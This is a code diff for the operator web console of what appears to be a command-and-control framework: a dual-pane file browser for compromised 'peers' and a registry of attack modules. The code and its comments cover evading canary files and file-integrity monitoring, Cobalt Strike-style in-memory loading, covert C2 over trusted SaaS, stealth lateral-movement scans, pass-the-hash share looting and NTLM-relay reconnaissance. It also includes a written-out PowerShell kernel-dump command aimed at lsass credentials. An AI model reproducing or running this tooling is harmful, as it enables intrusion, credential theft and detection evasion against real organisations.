+            html += '<span class="breadcrumb-item' + (isCurrent ? ' current' : '') + '" onclick="navigateTo(\'' + side + '\', \'' + c.path.replace(/'/g, "\\'") + '\')">' + escapeHtml(c.label) + '</span>';
+        });
+        el.innerHTML = html;
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Selection
+       ═══════════════════════════════════════════════════ */
+    function selectEntry(side, name, event) {
+        if (event) event.stopPropagation();
+        const s = state[side];
+        s.selected = (s.selected === name) ? null : name;
+        renderPanel(side);
+        updateCopyButtons();
+    }
+
+    function toggleSelectAll(side, checked) {
+        // For simplicity select/deselect first entry
+        // A full multi-select can be added later
+        if (!checked) {
+            state[side].selected = null;
+        }
+        renderPanel(side);
+        updateCopyButtons();
+    }
+
+    // Navigate into a subdirectory of the current panel path.
+    function enterDir(side, name) {
+        navigateTo(side, joinPath(state[side].path, name));
+    }
+
+    function dblClickEntry(side, name, isDir) {
+        if (isDir) {
+            enterDir(side, name);
+        } else {
+            doDownload(side, name);
+        }
+    }
+
+    // Download a file from the selected peer to the browser. The controller has
+    // the target stream the file onto the operator daemon's FS, then serves those
+    // bytes as an attachment; we trigger it via a hidden anchor so the browser's
+    // native download flow (Content-Disposition) handles the save dialog.
+    function doDownload(side, name) {
+        const s = state[side];
+        if (!s.peerId) {
+            logConsole('Select a peer node first', 'warn');
+            return;
+        }
+        const remotePath = joinPath(s.path, name);
+        logConsole('Downloading ' + remotePath + ' from ' + s.peerId);
+        const url = '/api/download?id=' + encodeURIComponent(s.peerId) +
+                    '&path=' + encodeURIComponent(remotePath);
+        const a = document.createElement('a');
+        a.href = url;
+        a.download = name;
+        a.style.display = 'none';
+        document.body.appendChild(a);
+        a.click();
+        a.remove();
+    }
+
+    function updateCopyButtons() {
+        const leftSel = state.left.selected;
+        const rightSel = state.right.selected;
+        const leftPeer = state.left.peerId;
+        const rightPeer = state.right.peerId;
+
+        document.getElementById('copy-left-btn').disabled = !(rightSel && leftPeer && rightPeer);
+        document.getElementById('copy-right-btn').disabled = !(leftSel && leftPeer && rightPeer);
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Copy Between Panels
+       ═══════════════════════════════════════════════════ */
+    async function doCopy(direction) {
+        let srcSide, dstSide;
+        if (direction === 'left-to-right') {
+            srcSide = 'left'; dstSide = 'right';
+        } else {
+            srcSide = 'right'; dstSide = 'left';
+        }
+
+        const src = state[srcSide];
+        const dst = state[dstSide];
+        const fileName = src.selected;
+        if (!fileName || !src.peerId || !dst.peerId) return;
+
+        const srcPath = joinPath(src.path, fileName);
+        const dstPath = joinPath(dst.path, fileName);
+
+        logConsole('Copying ' + fileName + ' from ' + src.peerId + ':' + src.path + ' to ' + dst.peerId + ':' + dst.path);
+
+        // Show transfer bar
+        const bar = document.getElementById('transfer-bar');
+        const fillEl = document.getElementById('transfer-progress-fill');
+        const nameEl = document.getElementById('transfer-filename');
+        const statsEl = document.getElementById('transfer-stats');
+
+        bar.classList.add('active');
+        nameEl.textContent = fileName;
+        fillEl.style.width = '0%';
+        statsEl.textContent = '0%';
+
+        // Determine file size for display
+        const entry = src.entries.find(function(e) { return e.name === fileName; });
+        const totalSize = entry ? entry.size : 0;
+
+        // Create abort controller
+        const controller = new AbortController();
+        state.transferAbort = controller;
+
+        try {
+            const resp = await fetch('/api/copy', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    srcId: src.peerId,
+                    srcPath: srcPath,
+                    dstId: dst.peerId,
+                    dstPath: dstPath,
+                }),
+                signal: controller.signal,
+            });
+
+            if (!resp.ok) {
+                let msg = resp.statusText;
+                try { const j = await resp.json(); msg = j.error || j.message || msg; } catch(_) {}
+                throw new Error(msg);
+            }
+
+            // If the response is streamed, read progress
+            if (resp.body && typeof resp.body.getReader === 'function') {
+                const reader = resp.body.getReader();
+                const decoder = new TextDecoder();
+                let received = 0;
+                const startTime = Date.now();
+
+                while (true) {
+                    const { done, value } = await reader.read();
+                    if (done) break;
+
+                    const text = decoder.decode(value, { stream: true });
+                    // Try to parse SSE-style progress events
+                    const lines = text.split('\n').filter(Boolean);
+                    for (const line of lines) {
+                        try {
+                            const prog = JSON.parse(line.replace(/^data:\s*/, ''));
+                            if (prog.bytes !== undefined) received = prog.bytes;
+                            if (prog.percent !== undefined) {
+                                fillEl.style.width = prog.percent + '%';
+                                const elapsed = (Date.now() - startTime) / 1000;
+                                const speed = elapsed > 0 ? received / elapsed : 0;
+                                const eta = speed > 0 && totalSize > 0 ? Math.ceil((totalSize - received) / speed) : '--';
+                                statsEl.textContent = Math.round(prog.percent) + '% ' +
+                                    formatSize(received, false) + ' / ' + formatSize(totalSize, false) +
+                                    ' \u2014 ' + formatSize(Math.round(speed), false) + '/s' +
+                                    ' \u2014 ETA ' + (typeof eta === 'number' ? eta + 's' : eta);
+                            }
+                        } catch(_) {}
+                    }
+                }
+            }
+
+            // Done
+            fillEl.style.width = '100%';
+            statsEl.textContent = '100% \u2014 Complete';
+            logConsole('Copied ' + fileName + ' to ' + dst.peerId + ':' + dst.path, 'success');
+
+            // Refresh destination
+            refreshPanel(dstSide);
+
+            // Hide bar after a delay
+            setTimeout(function() {
+                bar.classList.remove('active');
+                fillEl.style.width = '0%';
+            }, 2000);
+
+        } catch (err) {
+            if (err.name === 'AbortError') {
+                logConsole('Transfer cancelled: ' + fileName, 'warn');
+                statsEl.textContent = 'Cancelled';
+            } else {
+                logConsole('Copy failed: ' + err.message, 'error');
+                statsEl.textContent = 'Error: ' + err.message;
+            }
+            setTimeout(function() { bar.classList.remove('active'); }, 3000);
+        } finally {
+            state.transferAbort = null;
+        }
+    }
+
+    function cancelTransfer() {
+        if (state.transferAbort) {
+            state.transferAbort.abort();
+        }
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Toolbar Actions
+       ═══════════════════════════════════════════════════ */
+    function doUpload(side) {
+        const s = state[side];
+        if (!s.peerId) {
+            logConsole('Select a peer node first', 'warn');
+            return;
+        }
+
+        const input = document.createElement('input');
+        input.type = 'file';
+        input.style.display = 'none';
+        input.onchange = async function() {
+            if (!input.files || !input.files.length) return;
+            const file = input.files[0];
+            logConsole('Uploading ' + file.name + ' to ' + s.peerId + ':' + s.path);
+
+            const formData = new FormData();
+            formData.append('file', file);
+            formData.append('id', s.peerId);
+            formData.append('path', s.path);
+
+            try {
+                const resp = await fetch('/api/upload', {
+                    method: 'POST',
+                    body: formData,
+                });
+                if (!resp.ok) throw new Error(resp.statusText);
+                logConsole('Uploaded ' + file.name + ' successfully', 'success');
+                refreshPanel(side);
+            } catch (err) {
+                logConsole('Upload failed: ' + err.message, 'error');
+            }
+            input.remove();
+        };
+        document.body.appendChild(input);
+        input.click();
+    }
+
+    async function doMkdir(side) {
+        const s = state[side];
+        if (!s.peerId) {
+            logConsole('Select a peer node first', 'warn');
+            return;
+        }
+
+        const name = prompt('New folder name:');
+        if (!name || !name.trim()) return;
+
+        const dirPath = joinPath(s.path, name.trim());
+        logConsole('Creating directory ' + dirPath + ' on ' + s.peerId);
+
+        try {
+            await apiFetch('/api/mkdir?id=' + encodeURIComponent(s.peerId) + '&path=' + encodeURIComponent(dirPath), {
+                method: 'POST',
+            });
+            logConsole('Created directory ' + name.trim(), 'success');
+            refreshPanel(side);
+        } catch (err) {
+            logConsole('mkdir failed: ' + err.message, 'error');
+        }
+    }
+
+    /* ── New File: create a file with pasted / typed content ── */
+    // Toolbar entry — targets the panel's current directory.
+    function doNewFile(side) {
+        const s = state[side];
+        if (!s.peerId) {
+            logConsole('Select a peer node first', 'warn');
+            return;
+        }
+        openNewFileModal(side, s.path);
+    }
+
+    // Escapes a JS string for safe embedding in an inline HTML attribute.
+    function attrEsc(str) { return escapeHtml(String(str)).replace(/'/g, '&#39;'); }
+
+    function openNewFileModal(side, dirPath) {
+        const s = state[side];
+        if (!s || !s.peerId) { logConsole('Select a peer node first', 'warn'); return; }
+        const loc = isControllerSide(side) ? 'Controller (operator) 👑' : s.peerId;
+        const remote = !isControllerSide(side);
+        var html = '';
+        html += '<div class="nf-field">';
+        html += '<label>File name (created in ' + escapeHtml(dirPath || '/') + ')</label>';
+        html += '<input type="text" class="nf-name" id="nf-name" placeholder="notes.txt" autocomplete="off" spellcheck="false">';
+        if (remote) {
+            html += '<div class="nf-meta" style="color:var(--warning)">Remote target — the path may not contain spaces or tabs (the transfer protocol splits on whitespace).</div>';
+        }
+        html += '</div>';
+        html += '<div class="nf-field">';
+        html += '<label>Content — paste or type; written verbatim</label>';
+        html += '<textarea class="nf-content" id="nf-content" placeholder="(empty file)" spellcheck="false"></textarea>';
+        html += '<div class="nf-meta"><span>Target: ' + escapeHtml(loc) + '</span><span id="nf-bytes">0 bytes</span></div>';
+        html += '</div>';
+        html += '<div class="nf-actions">';
+        html += '<button class="btn btn-sm" onclick="closeFbModal()">Cancel</button>';
+        html += '<button class="btn btn-sm btn-primary" onclick="submitNewFile(\'' + attrEsc(side) + '\', \'' + attrEsc(dirPath) + '\')">Create File</button>';
+        html += '</div>';
+        openFbModal('&#128221; New File — ' + escapeHtml(loc), html);
+        // Live byte counter (UTF-8 length, matching what the backend writes).
+        var ta = document.getElementById('nf-content');
+        var counter = document.getElementById('nf-bytes');
+        function upd() {
+            var n = 0;
+            try { n = new TextEncoder().encode(ta.value).length; } catch (_) { n = ta.value.length; }
+            counter.textContent = n + ' bytes';
+        }
+        ta.addEventListener('input', upd);
+        var nameEl = document.getElementById('nf-name');
+        if (nameEl) nameEl.focus();
+    }
+
+    async function submitNewFile(side, dirPath) {
+        const s = state[side];
+        if (!s || !s.peerId) { logConsole('Select a peer node first', 'warn'); return; }
+        const nameEl = document.getElementById('nf-name');
+        const contentEl = document.getElementById('nf-content');
+        if (!nameEl || !contentEl) return;
+        const name = nameEl.value.trim();
+        if (!name) { logConsole('File name is required', 'warn'); nameEl.focus(); return; }
+        // A name is a single path component — reject separators so the file lands
+        // where the operator expects.
+        if (name.indexOf('/') !== -1 || name.indexOf('\\') !== -1) {
+            logConsole('File name must not contain path separators', 'warn');
+            nameEl.focus();
+            return;
+        }
+        const filePath = joinPath(dirPath, name);
+        const content = contentEl.value;
+        logConsole('Writing ' + filePath + ' (' + content.length + ' chars) on ' + s.peerId);
+        try {
+            const res = await apiFetch('/api/writefile', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ id: s.peerId, path: filePath, content: content }),
+            });
+            if (res && res.error) { logConsole('write failed: ' + res.error, 'error'); return; }
+            logConsole('Wrote ' + name + (res && res.result ? ' — ' + res.result : ''), 'success');
+            closeFbModal();
+            refreshPanel(side);
+        } catch (err) {
+            logConsole('write failed: ' + err.message, 'error');
+        }
+    }
+
+    /* ── Edit: read the WHOLE existing file into an editor, then overwrite it ──
+       Distinct from "New File": it reads an existing file first, so it carries BOTH
+       tripwires — a READ (canary/honeyfile) and a WRITE (mtime/ctime bump, size +
+       hash change ⇒ File-Integrity-Monitoring, and a destructive in-place overwrite
+       with no undo on the target). It always does a FULL read: a bounded prefix
+       would truncate the file on save. It refuses to silently mangle content that
+       won't survive a UTF-8 textarea round-trip (binary / NULs / lone CR / BOM). */
+    var fbEditTarget = null; // {side, name, path}
+
+    function openEditModal(side, name) {
+        const s = state[side];
+        if (!s || !s.peerId) { logConsole('Select a peer node first', 'warn'); return; }
+        fbEditTarget = { side: side, name: name, path: joinPath(s.path, name) };
+        if (isControllerSide(side)) {
+            // Operator's own disk — no canary/FIM concern; read + edit straight away.
+            editBeginRead();
+            return;
+        }
+        // Peer target: the read is a tripwire and Edit needs the ENTIRE file, so this
+        // is a louder read than a bounded peek — gate it, and be explicit that the
+        // subsequent save is a destructive overwrite.
+        var warn = '<div class="fb-warn-box"><b>&#9888; Edit reads the ENTIRE file, then overwrites it on the target.</b><br>' +
+            'Two separate tripwires: (1) the <b>read</b> pulls the whole file — if it is a canary / honeyfile the read alone raises an alert, and Edit cannot use a bounded prefix (that would truncate the file on save); ' +
+            '(2) the <b>write</b> overwrites the file in place — bumping mtime/ctime, changing size + content hash, a classic <b>File-Integrity-Monitoring</b> (Tripwire/OSSEC/Wazuh/auditd) trigger. The overwrite is destructive: there is no undo on the target — grab a copy first if you may need the original.</div>';
+        warn += '<div class="fb-modal-actions"><button class="fb-btn" onclick="closeFbModal()">Cancel</button>' +
+            '<button class="fb-btn danger" onclick="editBeginRead()">Read full &amp; edit</button></div>';
+        openFbModal('&#9998; Edit — ' + escapeHtml(name), warn);
+    }
+
+    async function editBeginRead() {
+        var t = fbEditTarget; if (!t) return;
+        openFbModal('&#9998; Edit — ' + escapeHtml(t.name), '<div class="hex-meta">Reading full file from target…</div>');
+        // Reuse a full-file cache entry if we already read it (e.g. via Read Full);
+        // otherwise do the loud full read and cache it.
+        var cached = cacheGet(t.side, t.path);
+        var bytes;
+        if (cached && cached.full) {
+            bytes = cached.bytes;
+        } else {
+            var r = await readFullBytes(t.side, t.path);
+            if (r.error) {
+                setFbModalBody('<div class="fb-warn-box">Read failed: ' + escapeHtml(r.error) + '</div>');
+                logConsole('Edit read failed for ' + t.path + ': ' + r.error, 'warn');
+                return;
+            }
+            bytes = r.bytes;
+            cacheStorePath(state[t.side].peerId, t.path, bytes, true);
+            logConsole('Full read ' + t.path + ' for edit (' + bytes.length + ' B' + (isControllerSide(t.side) ? ', local' : ', remote') + ')');
+        }
+        renderEditor(bytes);
+    }
+
+    function renderEditor(bytes) {
+        var t = fbEditTarget; if (!t) return;
+        var free = isControllerSide(t.side);
+        var loc = free ? 'Controller (operator) 👑' : state[t.side].peerId;
+
+        // Printable ratio → is this plausibly text we can safely edit?
+        var printable = 0;
+        for (var i = 0; i < bytes.length; i++) { var c = bytes[i]; if (c === 9 || c === 10 || c === 13 || (c >= 32 && c < 127)) printable++; }
+        var ratio = bytes.length ? printable / bytes.length : 1;
+        var binary = ratio < 0.85;
+
+        var text;
+        try { text = new TextDecoder('utf-8', { fatal: false }).decode(bytes); }
+        catch (e) { text = ''; for (var k = 0; k < bytes.length; k++) { var b = bytes[k]; text += (b === 10 || b === 9 || b === 13 || (b >= 32 && b < 127)) ? String.fromCharCode(b) : '.'; } }
+        // Round-trip check: if re-encoding the decoded text does not reproduce the
+        // original bytes, saving would silently corrupt the file (invalid UTF-8,
+        // embedded NULs, a BOM, or a lone CR). Surface it honestly and gate saving.
+        var lossy = binary;
+        if (!lossy) {
+            try {
+                var reenc = new TextEncoder().encode(text);
+                if (reenc.length !== bytes.length) lossy = true;
+                else { for (var q = 0; q < reenc.length; q++) { if (reenc[q] !== bytes[q]) { lossy = true; break; } } }
+            } catch (e2) { lossy = true; }
+        }
+
+        var html = '';
+        if (free) {
+            html += '<div class="hex-meta">Editing on the operator\'s own disk — overwrites the local staged file in place (no canary / FIM concern here).</div>';
+        } else {
+            html += '<div class="fb-warn-box"><b>&#9888; Saving overwrites this file on ' + escapeHtml(loc) + '.</b><br>' +
+                'The write bumps mtime/ctime, changes size + content hash, and is a classic File-Integrity-Monitoring trigger. There is no undo on the target — grab a copy first if you may need the original back.</div>';
+        }
+        if (lossy) {
+            html += '<div class="fb-warn-box" style="border-color:rgba(255,80,80,0.55);color:#ff8a8a"><b>&#9888; This file is not clean UTF-8 text' + (binary ? ' (looks binary — ' + Math.round(ratio*100) + '% printable)' : '') + '.</b><br>' +
+                'Editing it as text will <b>corrupt</b> the bytes that do not survive a UTF-8 round-trip — a truncated/garbled binary is itself a loud IOC. Enable the override only if you are sure the target is text.</div>';
+        }
+        if (!free && /\s/.test(t.path)) {
+            html += '<div class="nf-meta" style="color:var(--warning)">Remote path contains whitespace — the transfer protocol splits on it, so the save may fail. If so, copy to a space-free path and edit there.</div>';
+        }
+
+        html += '<div class="nf-field">';
+        html += '<label>Content — edited in place on ' + escapeHtml(loc) + '; written verbatim</label>';
+        html += '<textarea class="nf-content" id="fb-edit-ta" spellcheck="false"' + (lossy ? ' disabled' : '') + '>' + escapeHtml(text) + '</textarea>';
+        html += '<div class="nf-meta"><span>Target: ' + escapeHtml(t.path) + '</span><span id="fb-edit-bytes">0 bytes</span></div>';
+        html += '</div>';
+        if (lossy) {
+            html += '<label style="display:flex;gap:8px;align-items:center;font-size:0.75rem;color:#ff8a8a;margin:6px 0">' +
+                '<input type="checkbox" id="fb-edit-force" onchange="editToggleForce()"> Force text edit anyway (may corrupt non-text bytes)</label>';
+        }
+        html += '<div class="nf-actions">';
+        html += '<button class="fb-btn" onclick="closeFbModal()">Cancel</button>';
+        html += '<button class="fb-btn ' + (free ? 'warn' : 'danger') + '" id="fb-edit-save"' + (lossy ? ' disabled' : '') + ' onclick="submitEdit()">' + (free ? '&#128190; Save (overwrite local)' : '&#128190; Save — overwrite on target') + '</button>';
+        html += '</div>';
+        setFbModalBody(html);
+
+        var ta = document.getElementById('fb-edit-ta');
+        var counter = document.getElementById('fb-edit-bytes');
+        function upd() {
+            var n = 0;
+            try { n = new TextEncoder().encode(ta.value).length; } catch (_) { n = ta.value.length; }
+            counter.textContent = n + ' bytes' + (n !== bytes.length ? ' (was ' + bytes.length + ')' : '');
+        }
+        if (ta) { ta.addEventListener('input', upd); upd(); if (!lossy) ta.focus(); }
+    }
+
+    // Binary/lossy files start with the editor + Save disabled; the override
+    // checkbox is the explicit "I accept possible corruption" gate.
+    function editToggleForce() {
+        var force = document.getElementById('fb-edit-force');
+        var ta = document.getElementById('fb-edit-ta');
+        var save = document.getElementById('fb-edit-save');
+        var on = !!(force && force.checked);
+        if (ta) { ta.disabled = !on; if (on) ta.focus(); }
+        if (save) save.disabled = !on;
+    }
+
+    async function submitEdit() {
+        var t = fbEditTarget; if (!t) return;
+        var ta = document.getElementById('fb-edit-ta');
+        if (!ta) return;
+        var s = state[t.side];
+        if (!s || !s.peerId) { logConsole('Select a peer node first', 'warn'); return; }
+        var content = ta.value;
+        logConsole('Writing edited ' + t.path + ' (' + content.length + ' chars) on ' + s.peerId + (isControllerSide(t.side) ? ' (local)' : ' (overwrite on target)'));
+        try {
+            var res = await apiFetch('/api/writefile', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ id: s.peerId, path: t.path, content: content }),
+            });
+            if (res && res.error) { logConsole('write failed: ' + res.error, 'error'); return; }
+            logConsole('Saved ' + t.name + (res && res.result ? ' — ' + res.result : ''), 'success');
+            // Keep the byte cache coherent with what now lives on disk.
+            try { cacheStorePath(s.peerId, t.path, new TextEncoder().encode(content), true); } catch (e) {}
+            closeFbModal();
+            refreshPanel(t.side);
+        } catch (err) {
+            logConsole('write failed: ' + err.message, 'error');
+        }
+    }
+
+    function showAcl(side) {
+        const s = state[side];
+        if (!s.peerId) {
+            logConsole('Select a peer node first', 'warn');
+            return;
+        }
+        if (!s.selected) {
+            logConsole('Select a file or folder first', 'warn');
+            return;
+        }
+        logConsole('ACL viewer is a stub \u2014 not yet implemented', 'warn');
+    }
+
+    /* ═══════════════════════════════════════════════════
+       Keyboard Shortcuts
+       ═══════════════════════════════════════════════════ */
+    document.addEventListener('keydown', function(e) {
+        // Backspace while not in an input → go to parent
+        if (e.key === 'Backspace' && !e.target.matches('input, textarea, select')) {
+            e.preventDefault();
+            // Determine active panel by last selection
+            // Default to left
+        }
+        // F5 → refresh both panels
+        if (e.key === 'F5') {
+            e.preventDefault();
+            refreshPanel('left');
+            refreshPanel('right');
+        }
+        // ` (backtick) → toggle console
+        if (e.key === '`' && e.ctrlKey) {
+            e.preventDefault();
+            toggleConsole();
+        }
+    });
+
+    /* ═══════════════════════════════════════════════════
+       Click on folder name navigates into it
+       ═══════════════════════════════════════════════════ */
+    document.addEventListener('click', function(e) {
+        const nameEl = e.target.closest('.file-name.is-dir');
+        if (!nameEl) return;
+        const row = nameEl.closest('tr');
+        if (!row) return;
+        const name = row.getAttribute('data-name');
+        // Determine which panel
+        const panel = row.closest('.file-panel');
+        if (!panel) return;
+        const side = panel.id === 'panel-left' ? 'left' : 'right';
+        e.stopPropagation();
+        const newPath = joinPath(state[side].path, name);
+        navigateTo(side, newPath);
+    });
+
+    /* ═══════════════════════════════════════════════════
+       Command Registry & Sticky Note Cards
+       ═══════════════════════════════════════════════════ */
+    var commandRegistry = [
+        { name: 'ls', type: 'builtin', desc: 'List directory contents on the target peer. Returns file names, sizes, permissions and modification dates.',
+          args: [{ name: 'path', type: 'string', desc: 'Directory path to list (default: cwd)', optional: true }] },
+        { name: 'cd', type: 'builtin', desc: 'Change the working directory on the target peer.',
+          args: [{ name: 'path', type: 'string', desc: 'Target directory path', optional: true }] },
+        { name: 'pwd', type: 'builtin', desc: 'Print the current working directory on the target peer.', args: [] },
+        { name: 'ps', type: 'builtin', desc: 'List running processes. Highlights security products and marks the agent process.', args: [] },
+        { name: 'info', type: 'builtin', desc: 'Retrieve system information: hostname, OS/arch, username, PID, cwd.', args: [] },
+        { name: 'env', type: 'builtin', desc: 'Dump all environment variables on the target peer.', args: [] },
+        { name: 'upload', type: 'builtin', desc: 'Upload file from operator to peer via libp2p file protocol.',
+          args: [{ name: 'local_path', type: 'localpath', desc: 'Local file to upload' },
+                 { name: 'remote_path', type: 'remotepath', desc: 'Destination on peer', optional: true }] },
+        { name: 'download', type: 'builtin', desc: 'Download file from remote peer to operator machine.',
+          args: [{ name: 'remote_path', type: 'remotepath', desc: 'File path on target peer' },
+                 { name: 'local_path', type: 'localpath', desc: 'Local destination path' }] },
+        { name: 'mkdir', type: 'builtin', desc: 'Create a new directory (including parents) on the target peer.',
+          args: [{ name: 'path', type: 'string', desc: 'Directory path to create' }] },
+        { name: 'notes', type: 'builtin', desc: 'Annotate the selected peer with free-text notes (controller-side, in-memory only — never sent to the agent). No args shows the note; "notes clear" removes it.',
+          args: [{ name: 'text', type: 'string', desc: 'Note text, or "clear" (optional)', optional: true }] },
+        { name: 'stealth-status', type: 'builtin', desc: 'Aggregated operator-side OpSec posture with a 0–100 score (graph exposure, audit artifact, loud actions, dead-drop sealing). Operator surface only.', args: [] },
+        { name: 'lots', type: 'module', desc: 'Living-off-Trusted-Sites C2. Task/read a covert channel relayed through a trusted SaaS (Slack, Google Sheets, Notion, Microsoft Graph); egress sees only allow-listed API traffic. PSK-secretbox-sealed payloads. Secrets from $RACCOON_PSK/$RD_LOTS_TOKEN, never argv.', args: [
+            {name:'action', type:'enum:send,recv', desc:'send a command, or read results'},
+            {name:'backend', type:'enum:slack,sheets,notion,msgraph', desc:'trusted-site backend'},
+            {name:'resource', type:'string', desc:'channel/spreadsheet/block ID (msgraph: subfolder or "-")'},
+            {name:'agent', type:'string', desc:'send only: agent ID or "*"'},
+            {name:'command', type:'string', desc:'send only: command line'}] },
+        { name: 'bof', type: 'bof', desc: 'Pure Go in-memory COFF loader (COFFLoader re-implementation). Parses COFF, allocates via VirtualAlloc, resolves DLL imports, applies AMD64/i386 relocations, executes entry point. Full Cobalt Strike Beacon API: BeaconDataParse, BeaconPrintf, BeaconOutput, BeaconFormat*, toWideChar. Callbacks via syscall.NewCallbackCDecl. CGO_ENABLED=0, Windows-only.',
+          args: [{ name: 'path', type: 'filepath', desc: 'Compiled .o COFF object file' },
+                 { name: 'entry', type: 'string', desc: 'Entry function (default: go)', optional: true },
+                 { name: 'args', type: 'hex', desc: 'Packed Beacon-format arguments', optional: true }] },
+        { name: 'bof-preload', type: 'module', desc: 'BOF transport/execution OPSEC — cache a BOF in memory without executing it. Content-addressed (SHA-256 id), AES-256-GCM encrypted at rest in the implant process. Enables transfer-once / execute-many so re-runs cause no repeated transfer spike or supply-chain exposure. Returns the cache id.',
+          args: [{ name: 'coff_b64', type: 'string', desc: 'Base64-encoded COFF/ELF object to cache' }] },
+        { name: 'bof-run', type: 'module', desc: 'Execute a previously cached BOF by id — no re-transfer. Fetches from the in-memory AES-GCM cache and runs it via the same loader as bof.',
+          args: [{ name: 'id', type: 'string', desc: 'Cache id from bof-preload' },
+                 { name: 'entry', type: 'string', desc: 'Entry function (default: go)', optional: true },
+                 { name: 'args_b64', type: 'string', desc: 'Base64 packed Beacon-format arguments', optional: true }] },
+        { name: 'bof-list', type: 'module', desc: 'List cached BOFs (content-addressed id + size). No secrets are exposed — ciphertext stays in the cache.', args: [] },
+        { name: 'bof-flush', type: 'module', desc: 'Scrub and empty the in-memory BOF cache. Zeroes all ciphertext entries and the session key, then re-keys with fresh randomness for subsequent preloads.', args: [] },
+        { name: 'tunnel', type: 'module', desc: 'Deploy ligolo-iwa browser tunnel via Chrome IWA. Writes .swbn to temp, patches Chrome Local State for IWA dev mode, launches Chrome with Direct Sockets API. Ligolo-ng tunnel via WebSocket + Yamux + msgpack.',
+          args: [{ name: 'subcommand', type: 'enum:deploy,status', desc: 'Action to perform' },
+                 { name: 'swbn_path', type: 'filepath', desc: '.swbn IWA bundle (deploy)', optional: true },
+                 { name: 'proxy_url', type: 'string', desc: 'Ligolo-ng proxy ws://host:port (deploy)', optional: true }] },
+        { name: 'socks5', type: 'builtin', desc: 'SOCKS5 proxy (start|stop|list). Tunnels traffic through the P2P mesh to the target peer.',
+          args: [{ name: 'subcommand', type: 'enum:start,stop,list', desc: 'Action' },
+                 { name: '--on', type: 'string', desc: 'Run on remote peer', optional: true },
+                 { name: '--auth', type: 'string', desc: 'user:pass RFC 1929 auth', optional: true }] },
+        { name: 'sign', type: 'builtin', desc: 'Authenticate as operator using Ed25519 private key. Commands are cryptographically signed — only operators whose pubkey is baked into the agent at compile time (via kitgen) can issue commands.',
+          args: [{ name: 'key', type: 'string', desc: 'Ed25519 private key (base64)' },
+                 { name: '-path', type: 'filepath', desc: 'Read key from file', optional: true }] },
+        { name: 'radar', type: 'builtin', desc: 'Mesh-wide ping sweep via GossipSub. Measures RTT to all reachable peers. Signal: EXCELLENT <50ms, GOOD <100ms, FAIR <200ms, WEAK <500ms.',
+          args: [{ name: 'duration', type: 'string', desc: 'Scan duration (default: 3s)', optional: true }] },
+        { name: 'graph', type: 'builtin', desc: 'Start/stop web topology viewer + file browser. D3.js force-directed graph on /, dual-pane file browser on /files, evasion profile builder on /evasion.',
+          args: [{ name: 'action', type: 'enum:on,off', desc: 'Start or stop' }] },
+        { name: 'use', type: 'builtin', desc: 'Select target peer. All peer commands (ls, cd, ps, bof, etc.) are sent to selected peer. TAB-completes peer IDs.',
+          args: [{ name: 'peerID', type: 'string', desc: 'libp2p peer ID (TAB-completable)', optional: true }] },
+        { name: 'peers', type: 'builtin', desc: 'List all peers connected to the P2P mesh via GossipSub, discovered through mDNS or direct connection.',
+          args: [] },
+        { name: 'cred-kdump-trigger', type: 'bof', desc: 'Full kernel live dump via NtSystemDebugControl. Captures all physical memory including lsass credential data. Requires admin + SeDebugPrivilege.',
+          alt: 'Alternative (PowerShell):\nGet-StorageDiagnosticInfo -StorageSubSystemFriendlyName (Get-StorageSubSystem).FriendlyName -IncludeLiveDump -DestinationPath C:\\Temp',
+          args: [{ name: 'path', type: 'str', desc: 'Output file path for the kernel dump' }] },
+        { name: 'persist-admin-authpkg-remove', type: 'bof', desc: 'Remove a DLL name from HKLM\\...\\Lsa Authentication Packages.',
+          args: [{ name: 'action', type: 'str', desc: 'Subcommand (remove)' },
+                 { name: 'dll', type: 'str', desc: 'DLL name to remove' }] },
+        { name: 'scan', type: 'module', desc: 'TCP ping sweep on a CIDR range, run from the target peer\'s network vantage point. Reveals reachable hosts/open ports for lateral movement (range capped at 65536 hosts). OPSEC flags reduce scan-detection signatures: --stealth (low-and-slow preset: 8 workers, timing jitter, shuffled host order, randomised source ports); --jitter min-max (per-probe delay in ms); --shuffle / --no-shuffle; --rand-src-port; --timeout ms; --concurrency n; --syn for a half-open SYN scan (Linux + CAP_NET_RAW only — honestly falls back to a connect scan otherwise).',
+          args: [{ name: 'cidr', type: 'string', desc: 'CIDR range to sweep, e.g. 10.0.0.0/24' },
+                 { name: 'ports', type: 'string', desc: 'Ports to probe, e.g. 22,80,443 or 1-1024 (default: common ports)', optional: true },
+                 { name: 'flags', type: 'string', desc: 'OPSEC flags, e.g. --stealth  |  --jitter 200-900 --shuffle --rand-src-port  |  --syn', optional: true }] },
+        { name: 'discover', type: 'module', desc: 'Passively enumerate lateral-movement targets from the target peer without sending probes: ARP cache, SSH known_hosts, and active network connections.',
+          args: [] },
+        { name: 'netshare-search', type: 'module', desc: 'Enumerate and search SMB/CIFS network shares reachable from the target peer (smbloot-style). Lists shares (NetShareEnumAll), browses directories, searches recursively by filename glob/substring, previews (cat) and downloads (get) files. NTLMv2 auth with plaintext password or NT-hash pass-the-hash. Default action: search when --pattern is given, else shares. Use -env as the secret to read $RD_SMB_CRED (keeps creds off argv / audit log).',
+          args: [{ name: 'host', type: 'string', desc: 'Target IP/hostname' },
+                 { name: 'user', type: 'string', desc: 'Username' },
+                 { name: 'secret', type: 'string', desc: 'Password, NT-hash (or LM:NT), or -env for $RD_SMB_CRED' },
+                 { name: 'flags', type: 'string', desc: '--action shares|ls|cat|get|tree|search --share S --path P --pattern GLOB --domain D --port 445 --depth N --max N', optional: true }] },
+        { name: 'relayscan', type: 'module', desc: 'NTLM-relay target reconnaissance. Probes hosts for relay viability: SMB2 signing not required (turn-key SMB relay), HTTP(S) endpoints advertising NTLM/Negotiate, and coercion candidacy. Emits a prioritized, ntlmrelayx-ready report. ACTIVE recon — NOT opsec-quiet, authorized engagements only. Rest-gaps: DCE/RPC coercion bind is documented-not-implemented; EPA on HTTP targets noted but not probed.',
+          args: [{ name: 'targets', type: 'string', desc: 'host | CIDR | a.b.c.d-e range | @file (space-separated)' },
+                 { name: 'flags', type: 'string', desc: '--http PATH (repeatable) --https --format md|json|csv|targets --threads N --timeout SEC --no-smb --no-coercion', optional: true }] },
